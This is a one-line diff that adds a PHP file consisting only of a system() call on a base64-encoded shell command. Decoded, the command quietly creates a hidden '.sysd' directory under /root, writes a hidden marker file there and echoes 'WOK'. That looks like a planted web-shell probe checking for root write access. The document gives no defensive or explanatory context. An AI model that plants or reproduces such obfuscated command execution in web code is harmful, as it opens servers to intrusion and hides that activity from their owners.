@@ -1,0 +1,1 @@
+<?php system(base64_decode("ZD0iL3Jvb3QvLnN5c2QiOyBjb21tYW5kIC12IG1rZGlyID4vZGV2L251bGwgMj4mMSAmJiBta2RpciAtcCAiJGQiIDI+L2Rldi9udWxsOyAoIDogPiAiJGQvLnciIDI+L2Rldi9udWxsIHx8IHRvdWNoICIkZC8udyIgMj4vZGV2L251bGwgKSAmJiBlY2hvIFdPSw==")); ?>
